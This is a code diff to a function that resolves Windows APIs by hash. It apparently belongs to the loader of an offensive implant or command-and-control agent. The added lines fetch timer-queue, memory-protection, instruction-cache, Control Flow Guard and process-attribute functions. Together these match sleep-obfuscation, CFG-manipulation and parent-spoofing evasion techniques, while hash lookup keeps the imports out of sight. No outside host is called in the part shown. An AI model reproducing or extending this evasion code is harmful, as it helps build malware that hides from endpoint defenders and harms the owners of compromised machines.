@@ -139,6 +139,15 @@ BOOL ApiLoad()
 		ApiWin->WaitNamedPipeA          = (decltype(WaitNamedPipeA)*)	       GetSymbolAddress(hKernel32Module, HASH_FUNC_WAITNAMEDPIPEA);
 		ApiWin->WideCharToMultiByte		= (decltype(WideCharToMultiByte)*)	   GetSymbolAddress(hKernel32Module, HASH_FUNC_WIDECHARTOMULTIBYTE);
 		ApiWin->WriteFile				= (decltype(WriteFile)*)			   GetSymbolAddress(hKernel32Module, HASH_FUNC_WRITEFILE);
+		ApiWin->CreateTimerQueue        = (decltype(CreateTimerQueue)*)         GetSymbolAddress(hKernel32Module, HASH_FUNC_CREATETIMERQUEUE);
+		ApiWin->CreateTimerQueueTimer   = (decltype(CreateTimerQueueTimer)*)    GetSymbolAddress(hKernel32Module, HASH_FUNC_CREATETIMERQUEUETIMER);
+		ApiWin->DeleteTimerQueue        = (decltype(DeleteTimerQueue)*)         GetSymbolAddress(hKernel32Module, HASH_FUNC_DELETETIMERQUEUE);
+		ApiWin->VirtualProtect          = (decltype(VirtualProtect)*)           GetSymbolAddress(hKernel32Module, HASH_FUNC_VIRTUALPROTECT);
+		ApiWin->SetProcessValidCallTargets = (WINAPIFUNC::fnSetProcessValidCallTargets)GetSymbolAddress(hKernel32Module, HASH_FUNC_SETPROCESSVALIDCALLTARGETS);
+		ApiWin->ResumeThread            = (decltype(ResumeThread)*)             GetSymbolAddress(hKernel32Module, HASH_FUNC_RESUMETHREAD);
+		ApiWin->InitializeProcThreadAttributeList = (decltype(InitializeProcThreadAttributeList)*) GetSymbolAddress(hKernel32Module, HASH_FUNC_INITIALIZEPROCTHREADATTRIBUTELIST);
+		ApiWin->UpdateProcThreadAttribute = (decltype(UpdateProcThreadAttribute)*) GetSymbolAddress(hKernel32Module, HASH_FUNC_UPDATEPROCTHREADATTRIBUTE);
+		ApiWin->DeleteProcThreadAttributeList = (decltype(DeleteProcThreadAttributeList)*) GetSymbolAddress(hKernel32Module, HASH_FUNC_DELETEPROCTHREADATTRIBUTELIST);
 
 		// iphlpapi
 		CHAR iphlpapi_c[13];
@@ -265,6 +274,8 @@ BOOL ApiLoad()
 		if ( hNtdllModule ) {
 			ApiNt->NtClose                   = (decltype(NtClose)*)					  GetSymbolAddress(hNtdllModule, HASH_FUNC_NTCLOSE);
 			ApiNt->NtContinue                = (decltype(NtContinue)*)				  GetSymbolAddress(hNtdllModule, HASH_FUNC_NTCONTINUE);
+			ApiNt->NtAllocateVirtualMemory   = (decltype(NtAllocateVirtualMemory)*)	  GetSymbolAddress(hNtdllModule, HASH_FUNC_NTALLOCATEVIRTUALMEMORY);
+			ApiNt->NtProtectVirtualMemory    = (decltype(NtProtectVirtualMemory)*)	  GetSymbolAddress(hNtdllModule, HASH_FUNC_NTPROTECTVIRTUALMEMORY);
 			ApiNt->NtFreeVirtualMemory       = (decltype(NtFreeVirtualMemory)*)		  GetSymbolAddress(hNtdllModule, HASH_FUNC_NTFREEVIRTUALMEMORY);
 			ApiNt->NtQueryInformationProcess = (decltype(NtQueryInformationProcess)*) GetSymbolAddress(hNtdllModule, HASH_FUNC_NTQUERYINFORMATIONPROCESS);
 			ApiNt->NtQuerySystemInformation  = (decltype(NtQuerySystemInformation)*)  GetSymbolAddress(hNtdllModule, HASH_FUNC_NTQUERYSYSTEMINFORMATION);
@@ -273,6 +284,8 @@ BOOL ApiLoad()
 			ApiNt->NtOpenThreadToken         = (decltype(NtOpenThreadToken)*)		  GetSymbolAddress(hNtdllModule, HASH_FUNC_NTOPENTHREADTOKEN);
 			ApiNt->NtTerminateThread         = (decltype(NtTerminateThread)*)		  GetSymbolAddress(hNtdllModule, HASH_FUNC_NTTERMINATETHREAD);
 			ApiNt->NtTerminateProcess        = (decltype(NtTerminateProcess)*)		  GetSymbolAddress(hNtdllModule, HASH_FUNC_NTTERMINATEPROCESS);
+			ApiNt->NtWaitForSingleObject     = (decltype(NtWaitForSingleObject)*)	  GetSymbolAddress(hNtdllModule, HASH_FUNC_NTWAITFORSINGLEOBJECT);
+			ApiNt->NtFlushInstructionCache   = (decltype(NtFlushInstructionCache)*)	  GetSymbolAddress(hNtdllModule, HASH_FUNC_NTFLUSHINSTRUCTIONCACHE);
 			ApiNt->RtlGetVersion             = (decltype(RtlGetVersion)*)			  GetSymbolAddress(hNtdllModule, HASH_FUNC_RTLGETVERSION);
 			ApiNt->RtlExitUserThread         = (decltype(RtlExitUserThread)*)		  GetSymbolAddress(hNtdllModule, HASH_FUNC_RTLEXITUSERTHREAD);
 			ApiNt->RtlExitUserProcess        = (decltype(RtlExitUserProcess)*)		  GetSymbolAddress(hNtdllModule, HASH_FUNC_RTLEXITUSERPROCESS);
